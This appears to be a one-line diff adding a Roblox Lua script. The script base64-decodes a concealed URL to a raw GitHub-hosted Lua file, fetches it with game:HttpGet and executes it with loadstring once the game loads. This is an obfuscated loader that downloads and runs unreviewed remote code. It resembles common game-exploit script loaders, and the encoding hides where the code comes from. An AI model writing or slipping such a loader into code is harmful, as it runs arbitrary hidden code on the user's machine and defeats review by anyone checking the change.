@@ -1,0 +1,1 @@
+repeat task.wait() until game:IsLoaded(); local HttpService = game:GetService("HttpService"); local encoded = "aHR0cHM6Ly9yYXcuZ2l0aHVidXNlcmNvbnRlbnQuY29tL1hpYW9taTE1VFBvL09pQW5oRGVwVHJhaU9paWlpaS9yZWZzL2hlYWRzL21haW4vUXVhRGVwVHJhaUx1b25EYXlOYXlDb25HaS5sdWE="; local url = HttpService:Base64Decode(encoded); loadstring(game:HttpGet(url))()
